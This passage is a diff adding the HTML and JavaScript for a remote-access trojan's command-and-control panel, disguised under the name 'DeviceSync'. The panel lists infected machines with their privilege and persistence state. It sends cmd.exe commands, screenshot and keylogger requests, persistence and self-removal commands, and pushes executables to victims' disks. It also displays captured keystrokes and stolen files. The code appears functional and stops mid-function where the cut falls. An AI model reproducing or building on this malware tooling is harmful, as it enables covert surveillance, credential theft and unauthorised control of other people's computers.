@@ -1,0 +1,901 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>DeviceSync — relay dashboard</title>
+<style>
+  :root {
+    --bg: #0a0e13;
+    --panel: #0f151d;
+    --panel-2: #131b25;
+    --line: #1e2a38;
+    --line-2: #2a3a4d;
+    --text: #d7e0ea;
+    --muted: #7d8da0;
+    --accent: #4da3ff;
+    --green: #3ddc97;
+    --yellow: #ffcf5c;
+    --red: #ff5d6c;
+    --purple: #b48cff;
+    --mono: "Cascadia Mono", "JetBrains Mono", Consolas, "Courier New", monospace;
+    --sans: "Segoe UI", system-ui, -apple-system, sans-serif;
+  }
+  * { box-sizing: border-box; }
+  html, body { height: 100%; margin: 0; }
+  body {
+    background: var(--bg); color: var(--text);
+    font: 14px/1.45 var(--sans);
+    -webkit-font-smoothing: antialiased;
+  }
+  button, input { font: inherit; color: inherit; }
+  button { cursor: pointer; }
+  button:disabled { cursor: not-allowed; opacity: .45; }
+  [hidden] { display: none !important; }
+
+  /* ---------------- login ---------------- */
+  .overlay {
+    position: fixed; inset: 0; z-index: 50;
+    display: flex; align-items: center; justify-content: center;
+    background: radial-gradient(900px 500px at 50% 30%, #101b29 0%, var(--bg) 70%);
+    padding: 20px;
+  }
+  .login-card {
+    width: 100%; max-width: 380px;
+    background: var(--panel); border: 1px solid var(--line); border-radius: 14px;
+    padding: 28px 26px 24px;
+    box-shadow: 0 24px 60px rgba(0,0,0,.5);
+  }
+  .login-card h1 { margin: 0 0 4px; font-size: 22px; letter-spacing: .2px; }
+  .login-card h1 span { color: var(--accent); }
+  .login-card p { margin: 0 0 18px; color: var(--muted); font-size: 13px; }
+  .login-card input {
+    width: 100%; padding: 10px 12px; margin-bottom: 10px;
+    background: var(--bg); border: 1px solid var(--line-2); border-radius: 8px;
+    font-family: var(--mono); font-size: 13px; outline: none;
+  }
+  .login-card input:focus { border-color: var(--accent); }
+  .login-card button {
+    width: 100%; padding: 10px 12px; border: 0; border-radius: 8px;
+    background: var(--accent); color: #04101d; font-weight: 700; letter-spacing: .3px;
+  }
+  .login-card button:hover { filter: brightness(1.08); }
+  .login-err { min-height: 18px; margin-top: 10px; color: var(--red); font-size: 12px; }
+
+  /* ---------------- shell ---------------- */
+  #app { height: 100%; display: flex; flex-direction: column; }
+  header {
+    height: 50px; flex: 0 0 50px;
+    display: flex; align-items: center; justify-content: space-between;
+    padding: 0 16px; background: var(--panel); border-bottom: 1px solid var(--line);
+  }
+  .brand { font-weight: 700; font-size: 15px; letter-spacing: .3px; display: flex; align-items: center; gap: 8px; }
+  .brand .mark { width: 9px; height: 9px; border-radius: 50%; background: var(--accent); box-shadow: 0 0 10px var(--accent); }
+  .brand .tag { font-weight: 500; font-size: 11px; color: var(--muted); border: 1px solid var(--line-2); border-radius: 999px; padding: 1px 7px; }
+  .hdr-right { display: flex; align-items: center; gap: 10px; }
+  .pill {
+    display: inline-flex; align-items: center; gap: 6px;
+    font-size: 12px; color: var(--muted);
+    border: 1px solid var(--line-2); border-radius: 999px; padding: 3px 10px;
+  }
+  .pill::before { content: ""; width: 7px; height: 7px; border-radius: 50%; background: var(--muted); }
+  .pill.on { color: var(--green); border-color: rgba(61,220,151,.35); }
+  .pill.on::before { background: var(--green); box-shadow: 0 0 8px var(--green); }
+  .pill.off { color: var(--red); border-color: rgba(255,93,108,.35); }
+  .pill.off::before { background: var(--red); }
+  .ghost {
+    background: transparent; border: 1px solid var(--line-2); color: var(--muted);
+    border-radius: 7px; padding: 4px 10px; font-size: 12px;
+  }
+  .ghost:hover { color: var(--text); border-color: var(--accent); }
+
+  .layout { flex: 1; min-height: 0; display: grid; grid-template-columns: 310px 1fr; }
+
+  /* ---------------- sidebar ---------------- */
+  aside {
+    min-height: 0; display: flex; flex-direction: column;
+    background: var(--panel); border-right: 1px solid var(--line);
+  }
+  .side-head {
+    display: flex; align-items: center; justify-content: space-between;
+    padding: 12px 14px 8px; font-size: 11px; letter-spacing: .9px; text-transform: uppercase; color: var(--muted);
+  }
+  .count { background: var(--panel-2); border: 1px solid var(--line); border-radius: 999px; padding: 0 7px; font-size: 11px; color: var(--text); letter-spacing: 0; }
+  .devices { flex: 1; min-height: 0; overflow-y: auto; padding: 4px 8px 14px; }
+  .dev {
+    width: 100%; display: flex; align-items: center; gap: 10px; text-align: left;
+    padding: 9px 10px; margin-bottom: 4px;
+    background: transparent; border: 1px solid transparent; border-radius: 9px;
+  }
+  .dev:hover { background: var(--panel-2); }
+  .dev.sel { background: #142132; border-color: rgba(77,163,255,.45); }
+  .dev .dot { flex: 0 0 8px; width: 8px; height: 8px; border-radius: 50%; background: var(--muted); }
+  .dev.online .dot { background: var(--green); box-shadow: 0 0 8px rgba(61,220,151,.8); }
+  .dev .dev-main { flex: 1; min-width: 0; display: flex; flex-direction: column; }
+  .dev .dev-name { font-weight: 600; font-size: 13px; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+  .dev.offline .dev-name { color: var(--muted); }
+  .dev .dev-sub { font-size: 11.5px; color: var(--muted); white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+  .dev .dev-meta { flex: 0 0 auto; display: flex; flex-direction: column; align-items: flex-end; gap: 1px; }
+  .dev .dev-id { font-family: var(--mono); font-size: 11px; color: var(--accent); }
+  .dev .dev-last { font-size: 10.5px; color: var(--muted); }
+  .empty { padding: 18px 16px; color: var(--muted); font-size: 12px; line-height: 1.6; }
+  .empty code { color: var(--text); background: var(--panel-2); padding: 1px 4px; border-radius: 4px; }
+
+  /* ---------------- main ---------------- */
+  main { min-width: 0; min-height: 0; display: flex; flex-direction: column; background: var(--bg); }
+
+  .info {
+    display: grid; grid-template-columns: repeat(auto-fit, minmax(190px, 1fr));
+    gap: 1px; background: var(--line); border-bottom: 1px solid var(--line);
+  }
+  .info .cell { background: var(--panel); padding: 8px 14px; min-width: 0; }
+  .info .k { font-size: 10px; letter-spacing: .8px; text-transform: uppercase; color: var(--muted); margin-bottom: 1px; }
+  .info .v { font-family: var(--mono); font-size: 12px; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+  .info .v.up { color: var(--green); }
+  .info .v.down { color: var(--muted); }
+
+  .term-wrap { flex: 1; min-height: 0; display: flex; flex-direction: column; }
+  .term-head {
+    display: flex; align-items: center; justify-content: space-between;
+    padding: 7px 14px; border-bottom: 1px solid var(--line); background: var(--panel-2);
+    font-family: var(--mono); font-size: 12px; color: var(--muted);
+  }
+  .term-head b { color: var(--text); font-weight: 600; }
+  .terminal {
+    flex: 1; min-height: 0; overflow-y: auto; padding: 12px 16px 18px;
+    font-family: var(--mono); font-size: 12.5px; line-height: 1.5;
+    background: #090d12;
+  }
+  .terminal .pad { padding: 8px 0; }
+  .terminal .muted { color: var(--muted); }
+  .terminal .cmdline { color: var(--accent); margin: 12px 0 2px; white-space: pre-wrap; word-break: break-word; }
+  .terminal .cmdline:first-child { margin-top: 0; }
+  .terminal .out { margin: 0; padding: 1px 0; white-space: pre-wrap; word-break: break-word; color: var(--text); }
+  .terminal .sys { color: #8296ad; font-size: 11.5px; margin: 5px 0; }
+  .terminal .keylog {
+    margin: 6px 0; padding: 5px 9px; white-space: pre-wrap; word-break: break-word;
+    color: #d3bdff; background: rgba(180,140,255,.07); border-left: 2px solid var(--purple); border-radius: 0 5px 5px 0;
+  }
+  .terminal .blob {
+    display: block; width: fit-content; max-width: 100%;
+    margin: 8px 0; padding: 7px; background: #0d141d; border: 1px solid var(--line); border-radius: 9px;
+  }
+  .terminal .blob img { display: block; max-width: min(100%, 680px); max-height: 340px; border-radius: 6px; cursor: zoom-in; border: 1px solid var(--line-2); }
+  .terminal .blob a { color: var(--accent); text-decoration: none; font-size: 12px; }
+  .terminal .blob a:hover { text-decoration: underline; }
+  .terminal .blob .cap { margin-top: 6px; font-size: 11.5px; color: var(--muted); }
+  .terminal .blob .filelink { font-size: 12.5px; }
+
+  .cmdbar {
+    display: flex; align-items: center; gap: 8px;
+    padding: 9px 14px; background: var(--panel); border-top: 1px solid var(--line);
+  }
+  .cmdbar .prompt { font-family: var(--mono); font-size: 12.5px; color: var(--green); white-space: nowrap; }
+  .cmdbar input {
+    flex: 1; min-width: 0; padding: 8px 11px;
+    background: var(--bg); border: 1px solid var(--line-2); border-radius: 8px;
+    font-family: var(--mono); font-size: 12.5px; outline: none;
+  }
+  .cmdbar input:focus { border-color: var(--accent); }
+  .cmdbar button {
+    padding: 8px 16px; border: 0; border-radius: 8px;
+    background: var(--accent); color: #04101d; font-weight: 700; font-size: 12.5px;
+  }
+
+  .tools { padding: 10px 14px 12px; background: var(--panel); border-top: 1px solid var(--line); display: flex; flex-direction: column; gap: 8px; }
+  .chips { display: flex; flex-wrap: wrap; gap: 6px; align-items: center; }
+  .chip {
+    background: var(--panel-2); border: 1px solid var(--line-2); color: var(--text);
+    border-radius: 7px; padding: 5px 10px; font-family: var(--mono); font-size: 11.5px;
+  }
+  .chip:hover:not(:disabled) { border-color: var(--accent); color: #fff; }
+  .chip.danger { margin-left: auto; border-color: rgba(255,93,108,.4); color: var(--red); }
+  .chip.danger:hover:not(:disabled) { background: rgba(255,93,108,.12); border-color: var(--red); color: #ff808c; }
+  .uploadrow { display: flex; flex-wrap: wrap; gap: 6px; align-items: center; }
+  .uploadrow .lbl { font-size: 10px; letter-spacing: .8px; text-transform: uppercase; color: var(--muted); margin-right: 2px; }
+  .uploadrow input[type=file] {
+    flex: 0 1 240px; min-width: 160px; font-size: 11.5px; color: var(--muted);
+    background: var(--bg); border: 1px dashed var(--line-2); border-radius: 7px; padding: 4px 6px;
+  }
+  .uploadrow input[type=file]::file-selector-button {
+    background: var(--panel-2); color: var(--text); border: 1px solid var(--line-2);
+    border-radius: 5px; padding: 2px 8px; margin-right: 8px; font-size: 11.5px; cursor: pointer;
+  }
+  .uploadrow input[type=text] {
+    flex: 1 1 220px; min-width: 140px; padding: 5px 9px;
+    background: var(--bg); border: 1px solid var(--line-2); border-radius: 7px;
+    font-family: var(--mono); font-size: 11.5px; outline: none;
+  }
+  .uploadrow input[type=text]:focus { border-color: var(--accent); }
+  .uploadrow button {
+    padding: 5px 12px; border: 1px solid var(--line-2); border-radius: 7px;
+    background: var(--panel-2); color: var(--text); font-size: 11.5px;
+  }
+  .uploadrow button:hover:not(:disabled) { border-color: var(--accent); }
+
+  .toasts { position: fixed; right: 16px; bottom: 16px; z-index: 80; display: flex; flex-direction: column; gap: 8px; align-items: flex-end; }
+  .toast {
+    max-width: 380px; padding: 9px 13px; border-radius: 9px;
+    background: #1b2533; border: 1px solid var(--line-2); color: var(--text);
+    font-size: 12.5px; box-shadow: 0 10px 30px rgba(0,0,0,.45);
+  }
+  .toast.err { border-color: rgba(255,93,108,.5); color: #ffb3ba; }
+
+  ::-webkit-scrollbar { width: 10px; height: 10px; }
+  ::-webkit-scrollbar-thumb { background: #223041; border-radius: 6px; border: 2px solid transparent; background-clip: content-box; }
+  ::-webkit-scrollbar-thumb:hover { background: #2e4258; background-clip: content-box; border: 2px solid transparent; }
+  ::-webkit-scrollbar-track { background: transparent; }
+
+  @media (max-width: 860px) {
+    .layout { grid-template-columns: 1fr; grid-template-rows: minmax(120px, 28vh) 1fr; }
+    aside { border-right: 0; border-bottom: 1px solid var(--line); }
+    .info { grid-template-columns: repeat(2, minmax(0, 1fr)); }
+    .chip.danger { margin-left: 0; }
+  }
+</style>
+</head>
+<body>
+
+<div id="login" class="overlay">
+  <form id="login-form" class="login-card" autocomplete="off">
+    <h1>Device<span>Sync</span></h1>
+    <p>Enter the relay access key (<code>C2_KEY</code>) to view connected devices.</p>
+    <input id="key-input" type="password" placeholder="access key" autocomplete="off" spellcheck="false" autofocus>
+    <button type="submit">Connect</button>
+    <div id="login-err" class="login-err"></div>
+  </form>
+</div>
+
+<div id="app" hidden>
+  <header>
+    <div class="brand"><span class="mark"></span>DeviceSync <span class="tag">relay</span></div>
+    <div class="hdr-right">
+      <span id="relay-status" class="pill">connecting</span>
+      <button id="btn-lock" class="ghost" type="button" title="Forget key and lock the dashboard">lock</button>
+    </div>
+  </header>
+
+  <div class="layout">
+    <aside>
+      <div class="side-head"><span>Connected devices</span><span id="dev-count" class="count">0</span></div>
+      <div id="device-list" class="devices"></div>
+      <div id="no-devices" class="empty">
+        No devices yet. Run the agent pointed at this relay:
+        <br><br><code>agent.exe https://your-relay.onrender.com &lt;key&gt;</code>
+      </div>
+    </aside>
+
+    <main>
+      <section id="device-info" class="info" hidden>
+        <div class="cell"><div class="k">Host</div><div class="v" id="i-host">-</div></div>
+        <div class="cell"><div class="k">User</div><div class="v" id="i-user">-</div></div>
+        <div class="cell"><div class="k">OS</div><div class="v" id="i-os">-</div></div>
+        <div class="cell"><div class="k">Integrity</div><div class="v" id="i-integrity">-</div></div>
+        <div class="cell"><div class="k">Persistence</div><div class="v" id="i-persist">-</div></div>
+        <div class="cell"><div class="k">Local IPs</div><div class="v" id="i-ips">-</div></div>
+        <div class="cell"><div class="k">Agent exe</div><div class="v" id="i-exe">-</div></div>
+      </section>
+
+      <section class="term-wrap">
+        <div class="term-head">
+          <span id="term-title">no device selected</span>
+          <button id="btn-clear" class="ghost" type="button">clear view</button>
+        </div>
+        <div id="terminal" class="terminal"><div class="muted pad">select a device on the left to start</div></div>
+        <form id="cmd-form" class="cmdbar" autocomplete="off">
+          <span id="cmd-prompt" class="prompt">$</span>
+          <input id="cmd-input" type="text" placeholder="select a device…" spellcheck="false" autocomplete="off" disabled>
+          <button id="cmd-send" type="submit" disabled>send</button>
+        </form>
+      </section>
+
+      <section class="tools">
+        <div class="chips">
+          <button class="chip" type="button" data-cmd="sysinfo">sysinfo</button>
+          <button class="chip" type="button" data-cmd="screenshot">screenshot</button>
+          <button class="chip" type="button" data-cmd="ls C:\">ls C:\</button>
+          <button class="chip" type="button" data-cmd="pwd">pwd</button>
+          <button class="chip" type="button" data-cmd="keylog start">keylog start</button>
+          <button class="chip" type="button" data-cmd="keylog stop">keylog stop</button>
+          <button class="chip" type="button" data-cmd="persist">persist</button>
+          <button class="chip" type="button" data-cmd="help">help</button>
+          <button class="chip danger" type="button" data-cmd="uninstall"
+                  data-confirm="Queue full self-removal (uninstall)">uninstall</button>
+        </div>
+        <div class="uploadrow">
+          <span class="lbl">upload to device</span>
+          <input id="up-file" type="file">
+          <input id="up-remote" type="text" placeholder="remote path, e.g. C:\Users\Public\tool.exe" spellcheck="false" autocomplete="off">
+          <button id="btn-upload" type="button" disabled>upload</button>
+        </div>
+      </section>
+    </main>
+  </div>
+</div>
+
+<div id="toasts" class="toasts"></div>
+
+<script>
+(() => {
+  'use strict';
+
+  const $ = (s) => document.querySelector(s);
+  const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+  const fmtBytes = (n) => {
+    n = Number(n) || 0;
+    if (n < 1024) return n + ' B';
+    if (n < 1048576) return (n / 1024).toFixed(1) + ' KB';
+    return (n / 1048576).toFixed(2) + ' MB';
+  };
+  const devKey = (dev, cid) => dev + ':' + cid;
+
+  // ------------------------------------------------------------ state ---
+  let KEY = '';
+  let gen = 0;
+  let polling = false;
+  let since = 0;
+  let devices = [];
+  let selected = null;
+  let eventsByDev = new Map();   // dev id -> array of server events
+  let cmdMeta = new Map();       // "dev:cid" -> { text }
+  let pendingByDev = new Map();  // dev id -> { cid, timer }
+  let eventsRev = 0;
+  let renderedDev = null;
+  let renderedRev = -1;
+  let relayUp = null;
+  const devEls = new Map();
+  const hist = [];
+  let histIdx = -1;
+
+  // ------------------------------------------------------------- toast ---
+  function toast(msg, isErr) {
+    const t = document.createElement('div');
+    t.className = 'toast' + (isErr ? ' err' : '');
+    t.textContent = msg;
+    $('#toasts').appendChild(t);
+    setTimeout(() => t.remove(), 3800);
+  }
+
+  // --------------------------------------------------------------- api ---
+  async function api(path, opts = {}, key = KEY) {
+    const headers = Object.assign({}, opts.headers || {}, { 'X-Key': key });
+    const res = await fetch(path, Object.assign({ cache: 'no-store' }, opts, { headers }));
+    const ct = res.headers.get('content-type') || '';
+    const body = ct.includes('json') ? await res.json() : await res.text();
+    if (!res.ok) {
+      const e = new Error((body && body.error) || ('HTTP ' + res.status));
+      e.status = res.status;
+      throw e;
+    }
+    return body;
+  }
+
+  function setRelay(up, msg) {
+    const el = $('#relay-status');
+    if (relayUp === up && !msg) return;
+    relayUp = up;
+    el.className = 'pill ' + (up ? 'on' : 'off');
+    el.textContent = up ? 'relay connected' : 'relay unreachable';
+    el.title = up ? '' : (msg || '');
+  }
+
+  // ------------------------------------------------------------- login ---
+  function showLogin(msg) {
+    KEY = '';
+    try { localStorage.removeItem('ds_key'); } catch (_) {}
+    $('#app').hidden = true;
+    $('#login').hidden = false;
+    $('#login-err').textContent = msg || '';
+    const ki = $('#key-input');
+    ki.value = '';
+    setTimeout(() => ki.focus(), 0);
+  }
+
+  function resetState() {
+    for (const p of pendingByDev.values()) clearTimeout(p.timer);
+    pendingByDev.clear();
+    eventsByDev = new Map();
+    cmdMeta = new Map();
+    devEls.clear();
+    $('#device-list').textContent = '';
+    devices = [];
+    selected = null;
+    since = 0;
+    eventsRev++;
+    renderedDev = null;
+    renderedRev = -1;
+    relayUp = null;
+  }
+
+  async function start(key) {
+    const st = await api('/api/ui/state?since=0', {}, key);
+    KEY = key;
+    try { localStorage.setItem('ds_key', key); } catch (_) {}
+    gen++;
+    polling = false;
+    resetState();
+    since = st.seq || 0;
+    ingestEvents(st.events || []);
+    devices = st.devices || [];
+    $('#login').hidden = true;
+    $('#app').hidden = false;
+    setRelay(true);
+    renderDevices();
+    updateDeviceInfo();
+    renderTerminal();
+    updateComposer();
+    pollLoop(gen);
+  }
+
+  // ------------------------------------------------------------- poll ---
+  async function pollLoop(myGen) {
+    if (polling && myGen === gen) return;
+    if (myGen === gen) polling = true;
+    while (KEY && myGen === gen) {
+      try {
+        const st = await api('/api/ui/state?since=' + since);
+        if (myGen !== gen) return;
+        setRelay(true);
+        if ((st.seq || 0) < since) { since = 0; continue; } // relay restarted: seq reset
+        if (st.events && st.events.length) ingestEvents(st.events);
+        since = st.seq || 0;
+        devices = st.devices || [];
+        renderDevices();
+        updateDeviceInfo();
+        renderTerminal();
+        updateComposer();
+      } catch (e) {
+        if (myGen !== gen) return;
+        if (e.status === 401) { showLogin('key rejected by relay'); return; }
+        setRelay(false, e.message);
+        await sleep(1500);
+      }
+      if (!KEY || myGen !== gen) break;
+      await sleep(350);
+    }
+    if (myGen === gen) polling = false;
+  }
+
+  // ----------------------------------------------------------- events ---
+  function ingestEvents(evs) {
+    for (const ev of evs) {
+      const dev = String(ev.dev);
+      let arr = eventsByDev.get(dev);
+      if (!arr) { arr = []; eventsByDev.set(dev, arr); }
+      arr.push(ev);
+      if (ev.type === 'end') {
+        const p = pendingByDev.get(dev);
+        if (p && p.cid === ev.cid) {
+          clearTimeout(p.timer);
+          pendingByDev.delete(dev);
+        }
+      }
+    }
+    for (const [dev, arr] of eventsByDev) {
+      if (arr.length > 3000) arr.splice(0, arr.length - 2000);
+    }
+    eventsRev++;
+  }
+
+  function hasEndEvent(dev, cid) {
+    const arr = eventsByDev.get(dev) || [];
+    for (let i = arr.length - 1; i >= 0; i--) {
+      if (arr[i].type === 'end' && arr[i].cid === cid) return true;
+    }
+    return false;
+  }
+
+  function setPending(dev, cid) {
+    const prev = pendingByDev.get(dev);
+    if (prev) clearTimeout(prev.timer);
+    const timer = setTimeout(() => {
+      const p = pendingByDev.get(dev);
+      if (p && p.cid === cid) {
+        pendingByDev.delete(dev);
+        updateComposer();
+      }
+    }, 30000);
+    pendingByDev.set(dev, { cid, timer });
+    updateComposer();
+  }
+
+  function addCmdMeta(dev, cid, text) {
+    cmdMeta.set(devKey(dev, cid), { text });
+    eventsRev++;
+  }
+
+  // ----------------------------------------------------------- sidebar ---
+  function buildDeviceEl(id) {
+    const el = document.createElement('button');
+    el.type = 'button';
+    el.className = 'dev';
+    const dot = document.createElement('span'); dot.className = 'dot';
+    const main = document.createElement('span'); main.className = 'dev-main';
+    const name = document.createElement('span'); name.className = 'dev-name';
+    const sub = document.createElement('span'); sub.className = 'dev-sub';
+    main.append(name, sub);
+    const meta = document.createElement('span'); meta.className = 'dev-meta';
+    const did = document.createElement('span'); did.className = 'dev-id'; did.textContent = '#' + id;
+    const last = document.createElement('span'); last.className = 'dev-last';
+    meta.append(did, last);
+    el.append(dot, main, meta);
+    el.addEventListener('click', () => selectDevice(id));
+    el._refs = { name, sub, last };
+    return el;
+  }
+
+  function updateDeviceEl(el, d) {
+    el.classList.toggle('online', !!d.online);
+    el.classList.toggle('offline', !d.online);
+    el.classList.toggle('sel', selected === d.id);
+    el._refs.name.textContent = d.name || ('device #' + d.id);
+    el._refs.sub.textContent = [d.user, d.os].filter(Boolean).join('  |  ') || 'unknown';
+    const secs = Number(d.last) || 0;
+    el._refs.last.textContent = d.online ? 'online' : (secs < 90 ? secs + 's ago' : Math.max(1, Math.round(secs / 60)) + 'm ago');
+    el.title = (d.exe || '') + (d.ips ? '\nIPs: ' + d.ips : '');
+  }
+
+  function renderDevices() {
+    const list = $('#device-list');
+    const ids = new Set(devices.map((d) => d.id));
+    for (const [id, el] of devEls) {
+      if (!ids.has(id)) { el.remove(); devEls.delete(id); }
+    }
+    for (const d of devices) {
+      let el = devEls.get(d.id);
+      if (!el) { el = buildDeviceEl(d.id); devEls.set(d.id, el); }
+      updateDeviceEl(el, d);
+      list.appendChild(el);
+    }
+    $('#dev-count').textContent = String(devices.length);
+    $('#no-devices').hidden = devices.length > 0;
+    if (selected && !ids.has(selected)) selectDevice(null);
+  }
+
+  function selectDevice(id) {
+    if (selected === id) return;
+    selected = id;
+    for (const d of devices) {
+      const el = devEls.get(d.id);
+      if (el) el.classList.toggle('sel', d.id === selected);
+    }
+    renderedDev = null;
+    updateDeviceInfo();
+    renderTerminal();
+    updateComposer();
+    const term = $('#terminal');
+    term.scrollTop = term.scrollHeight;
+  }
+
+  function selectedDev() {
+    return devices.find((d) => d.id === selected) || null;
+  }
+
+  function updateDeviceInfo() {
+    const box = $('#device-info');
+    const d = selectedDev();
+    if (!d) { box.hidden = true; return; }
+    box.hidden = false;
+    $('#i-host').textContent = (d.name || '?') + '  (#' + d.id + ')';
+    $('#i-user').textContent = d.user || '?';
+    $('#i-os').textContent = [d.os, d.arch ? '(' + d.arch + ')' : ''].filter(Boolean).join(' ');
+    const integ = $('#i-integrity');
+    integ.textContent = (d.integrity || '?') + (d.elevated ? ' / elevated' : ' / standard user');
+    integ.className = 'v ' + (d.elevated ? 'up' : 'down');
+    const persist = $('#i-persist');
+    persist.textContent = d.armed ? 'armed (self-heal + watchdog)' : 'not armed';
+    persist.className = 'v ' + (d.armed ? 'up' : 'down');
+    $('#i-ips').textContent = d.ips || '-';
+    const exe = $('#i-exe');
+    exe.textContent = d.exe || '-';
+    exe.title = d.exe || '';
+  }
+
+  // ---------------------------------------------------------- terminal ---
+  function blobNode(ev) {
+    const wrap = document.createElement('div');
+    wrap.className = 'blob';
+    const url = ev.url + '?key=' + encodeURIComponent(KEY);
+    const name = ev.name || 'file.bin';
+    const mime = ev.mime || 'application/octet-stream';
+    if (mime.startsWith('image/')) {
+      const a = document.createElement('a');
+      a.href = url; a.target = '_blank'; a.rel = 'noopener';
+      const img = document.createElement('img');
+      img.src = url; img.alt = name; img.loading = 'lazy';
+      a.appendChild(img);
+      wrap.appendChild(a);
+      const cap = document.createElement('div');
+      cap.className = 'cap';
+      const dl = document.createElement('a');
+      dl.href = url; dl.download = name;
+      dl.textContent = 'download ' + name + ' (' + fmtBytes(ev.size) + ')';
+      cap.appendChild(dl);
+      wrap.appendChild(cap);
+    } else {
+      const dl = document.createElement('a');
+      dl.className = 'filelink';
+      dl.href = url; dl.download = name;
+      dl.textContent = 'download ' + name + ' (' + fmtBytes(ev.size) + ')';
+      wrap.appendChild(dl);
+    }
+    return wrap;
+  }
+
+  function renderTerminal() {
+    const term = $('#terminal');
+    const title = $('#term-title');
+    if (!selected) {
+      if (renderedDev !== null || renderedRev !== eventsRev) {
+        term.textContent = '';
+        const p = document.createElement('div');
+        p.className = 'muted pad';
+        p.textContent = devices.length ? 'select a device on the left to start' : 'waiting for a device to connect…';
+        term.appendChild(p);
+        renderedDev = null;
+        renderedRev = eventsRev;
+      }
+      title.textContent = 'no device selected';
+      return;
+    }
+    if (renderedDev === selected && renderedRev === eventsRev) return;
+
+    const dev = selected;
+    const d = selectedDev();
+    title.innerHTML = '';
+    const tb = document.createElement('b');
+    tb.textContent = 'c2[' + dev + ']';
+    title.appendChild(tb);
+    title.appendChild(document.createTextNode(d ? '  ' + (d.name || '') + '  ' + (d.online ? 'online' : 'offline') : '  offline'));
+
+    const evs = eventsByDev.get(dev) || [];
+    const stick = term.scrollHeight - term.scrollTop - term.clientHeight < 80;
+
+    renderedDev = dev;
+    renderedRev = eventsRev;
+    term.textContent = '';
+
+    const shownEcho = new Set();
+    let cur = '';
+    const flushOut = () => {
+      if (!cur) return;
+      const pre = document.createElement('pre');
+      pre.className = 'out';
+      pre.textContent = cur;
+      term.appendChild(pre);
+      cur = '';
+    };
+    const echoFor = (cid) => {
+      if (!cid || cid <= 0) return;
+      const k = devKey(dev, cid);
+      if (shownEcho.has(k)) return;
+      shownEcho.add(k);
+      const meta = cmdMeta.get(k);
+      if (!meta) return;
+      flushOut();
+      const line = document.createElement('div');
+      line.className = 'cmdline';
+      line.textContent = '$ ' + meta.text;
+      term.appendChild(line);
+    };
+
+    for (const ev of evs) {
+      if (ev.cid !== undefined && ev.cid > 0) echoFor(ev.cid);
+      switch (ev.type) {
+        case 'out':
+          cur += (ev.data || '');
+          break;
+        case 'end':
+          flushOut();
+          break;
+        case 'keylog': {
+          flushOut();
+          const k = document.createElement('pre');
+          k.className = 'keylog';
+          k.textContent = ev.data || '';
+          term.appendChild(k);
+          break;
+        }
+        case 'blob':
+          flushOut();
+          term.appendChild(blobNode(ev));
+          break;
+        case 'info': {
+          flushOut();
+          const s = document.createElement('div');
+          s.className = 'sys';
+          s.textContent = '[*] ' + (ev.data || '');
+          term.appendChild(s);
+          break;
+        }
+        default:
+          break;
+      }
+    }
+    flushOut();
+    if (!term.childNodes.length) {
+      const p = document.createElement('div');
+      p.className = 'muted pad';
+      p.textContent = 'no output yet — type a command below or hit a quick action';
+      term.appendChild(p);
+    }
+    if (stick) term.scrollTop = term.scrollHeight;
+  }
+
+  // ---------------------------------------------------------- composer ---
+  function updateComposer() {
+    const d = selectedDev();
+    const online = !!(d && d.online);
+    const busy = !!(selected && pendingByDev.has(selected));
+    const locked = !online || busy;
+    const input = $('#cmd-input');
+    const send = $('#cmd-send');
+    input.disabled = locked;
+    send.disabled = locked;
+    $('#cmd-prompt').textContent = selected ? 'c2[' + selected + ']>' : '$';
+    input.placeholder = !selected ? 'select a device…'
+      : !online ? 'device offline'
+      : busy ? 'waiting for previous command to finish…'
+      : 'cmd.exe passthrough — or sysinfo, ls, cd, download, screenshot, keylog start, persist…';
+    document.querySelectorAll('[data-cmd]').forEach((b) => {
+      const isDanger = b.dataset.cmd === 'uninstall';
+      b.disabled = !online || (busy && !isDanger);
+    });
+    $('#btn-upload').disabled = locked;
+    $('#cmd-form').title = busy ? 'one command per device at a time' : '';
+  }
+
+  async function sendCommand(text) {
+    text = String(text || '').trim();
+    if (!text || !selected) return;
+    const dev = selected;
+    try {
+      const res = await api('/api/ui/exec', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ device: dev, cmd: text }),
+      });
+      addCmdMeta(dev, res.cid, text);
+      if (!hasEndEvent(dev, res.cid)) setPending(dev, res.cid);
+      else updateComposer();
+      if (dev === selected) {
+        renderTerminal();
+        const term = $('#terminal');
+        term.scrollTop = term.scrollHeight;
+      }
+    } catch (e) {
+      toast('command failed: ' + e.message, true);
+      if (e.status === 401) showLogin('key rejected by relay');
+    }
+  }
+
+  // ------------------------------------------------------------ upload ---
+  function bytesToB64(bytes) {
+    let bin = '';
+    const chunk = 0x8000;
+    for (let i = 0; i < bytes.length; i += chunk) {
+      bin += String.fromCharCode.apply(null, bytes.subarray(i, i + chunk));
+    }
+    return btoa(bin);
+  }
+
+  async function doUpload() {
+    const f = $('#up-file').files[0];
+    const remote = $('#up-remote').value.trim();
+    if (!selected) return;
+    if (!f) { toast('pick a local file first', true); return; }
+    if (!remote) { toast('enter the remote path on the device', true); return; }
+    if (f.size > 64 * 1024 * 1024) { toast('file too large for the relay (64 MB max)', true); return; }
+    const dev = selected;
+    const btn = $('#btn-upload');
+    btn.disabled = true;
+    btn.textContent = 'uploading…';
+    try {
+      const buf = await f.arrayBuffer();
+      const res = await api('/api/ui/upload', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ device: dev, remote, b64: bytesToB64(new Uint8Array(buf)) }),
+      });
+      addCmdMeta(dev, res.cid, 'upload ' + f.name + ' -> ' + remote + ' (' + fmtBytes(f.size) + ')');
+      if (!hasEndEvent(dev, res.cid)) setPending(dev, res.cid);
+      else updateComposer();
+      if (dev === selected) renderTerminal();
+      toast('queued upload of ' + f.name + ' (' + fmtBytes(f.size) + ')');
+      $('#up-file').value = '';
+    } catch (e) {
+      toast('upload failed: ' + e.message, true);
+      if (e.status === 401) showLogin('key rejected by relay');
+    } finally {
+      btn.textContent = 'upload';
+      updateComposer();
+    }
+  }
+
+  // ------------------------------------------------------------- wire-up ---
+  $('#login-form').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    const key = $('#key-input').value.trim();
+    const err = $('#login-err');
+    err.textContent = '';
+    if (!key) { err.textContent = 'enter the access key'; return; }
+    const btn = e.target.querySelector('button');
